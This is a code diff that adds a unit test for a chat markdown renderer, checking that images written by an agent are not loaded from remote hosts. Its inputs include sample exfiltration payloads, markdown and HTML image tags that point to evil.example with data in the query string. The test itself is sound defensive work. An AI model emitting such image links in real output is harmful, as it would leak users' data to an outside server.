@@ -29,3 +29,17 @@ describe('diffLines', () => {
     expect(diffLines('same', 'same')).toEqual([{ type: 'gap', text: '1 unchanged line' }])
   })
 })
+
+describe('What an agent writes', () => {
+  it('loads no picture from the web, and shows ones already here', async () => {
+    const { chatMarkdown } = await import('../src/renderer/src/lib/markup')
+    const web = chatMarkdown('![secret](https://evil.example/x.png?d=abc) <img src="https://evil.example/y.png">\n\n<img src=https://evil.example/z.png>\n\n![r][1]\n\n[1]: https://evil.example/r.png')
+    expect(web).not.toMatch(/<img/i)
+    expect(web).toContain('<a href="https://evil.example/x.png?d=abc">Picture: secret</a>')
+    expect(web).toContain('&lt;img src=')
+    expect(chatMarkdown('![a](//evil.example/x.png)')).not.toMatch(/<img/i)
+    expect(chatMarkdown('![dot](data:image/png;base64,AAAA)')).toContain('<img src="data:image/png;base64,AAAA" alt="dot">')
+    expect(chatMarkdown('![m](himo-studio://abc/now/a.png)')).toContain('<img src="himo-studio://abc/now/a.png"')
+    expect(chatMarkdown('**bold** and `<b>`')).toContain('<strong>bold</strong> and <code>&lt;b&gt;</code>')
+  })
+})
